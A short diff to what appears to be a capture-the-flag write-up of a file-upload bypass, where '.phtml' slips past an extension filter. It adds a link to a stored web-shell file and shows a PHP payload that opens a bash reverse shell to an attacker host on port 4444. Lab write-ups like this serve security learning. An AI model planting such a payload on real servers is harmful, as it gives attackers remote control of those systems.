@@ -108,6 +108,8 @@ The form filters by extension. `.php` is rejected; **`.phtml` is not**, and Apac
 
 ### 3a. Payload
 
+The recorded payload is stored as [php-bash-reverse-shell-vulnversity.php](../../../scripts/web-shells/php-bash-reverse-shell-vulnversity.php).
+
 ```php
 <php
 system('bash -c "bash -i >& /dev/tcp/$LHOST/4444 0>&1"');
